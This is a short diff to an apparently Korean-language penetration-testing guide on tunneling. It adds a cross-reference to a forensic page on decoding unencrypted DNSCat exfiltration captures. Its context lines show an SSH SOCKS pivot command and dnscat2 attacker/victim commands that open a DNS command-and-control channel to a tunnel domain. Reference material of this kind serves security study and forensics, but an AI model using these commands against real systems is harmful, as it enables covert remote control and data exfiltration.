@@ -676,6 +676,8 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 Dnscat2는 DNS를 통해 암호화된 명령 및 제어 채널을 설정합니다. 아래 서버 및 클라이언트 명령은 문서에 안내된 사용법을 따릅니다.<sup>[[32]](#references)</sup>
 
+대신 **암호화되지 않은 DNSCat 유출 트래픽** 캡처 파일이 있다면 [DNSCat PCAP 디코딩 및 스트림 복구](../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/dnscat-exfiltration.md)를 참조하세요. 해당 포렌식 절차에는 암호화된 터널 설정과는 다른 사전 요구 사항이 있습니다.
+
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
 victim> ./dnscat2 tunneldomain.com
